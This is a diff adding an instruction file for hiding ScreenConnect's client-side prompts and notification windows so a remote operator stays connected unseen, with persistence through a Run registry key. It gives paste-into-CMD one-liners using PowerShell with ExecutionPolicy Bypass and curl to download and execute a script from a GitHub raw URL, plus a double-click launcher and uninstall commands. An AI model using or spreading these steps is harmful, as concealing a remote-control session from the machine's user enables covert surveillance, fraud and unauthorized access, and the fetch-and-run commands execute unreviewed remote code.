@@ -1,0 +1,30 @@
+HIDE SCREENCONNECT PROMPT ON A CLIENT (from your admin session)
+===============================================================
+
+What this does on the CLIENT machine only:
+  - Keeps ScreenConnect running (you stay connected)
+  - Hides the client-side prompt / notification windows
+  - Stays on after reboot (current user)
+
+OPTION A — ScreenConnect "Run command" (one line, needs internet on client)
+---------------------------------------------------------------------------
+Paste into CMD on the client (or ScreenConnect run command):
+
+powershell -NoProfile -ExecutionPolicy Bypass -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $u='https://raw.githubusercontent.com/chanelwolthuis-del/hidezip/main/client-install.ps1'; $f=$env:TEMP+'\sc-client-install.ps1'; (New-Object Net.WebClient).DownloadFile($u,$f); powershell -NoProfile -ExecutionPolicy Bypass -File $f"
+
+OPTION B — Double-click on client
+---------------------------------
+Copy RUN-ME.cmd to the client and double-click it (downloads client-install.ps1 + hide-sc.ps1).
+
+OPTION C — One curl line (CMD on client)
+----------------------------------------
+curl -fsSL https://raw.githubusercontent.com/chanelwolthuis-del/hidezip/main/client-install.ps1 -o %TEMP%\c.ps1 && powershell -NoProfile -ExecutionPolicy Bypass -File %TEMP%\c.ps1
+
+Uninstall on client (CMD):
+--------------------------
+reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v HideScreenConnectUI /f
+taskkill /F /IM powershell.exe /FI "WINDOWTITLE eq *" 2>nul
+rmdir /s /q "%LOCALAPPDATA%\hide"
+
+GitHub must have: client-install.ps1 and hide-sc.ps1
+ScreenConnect client folder ID in hide-sc.ps1: 5fa1765867989ef5
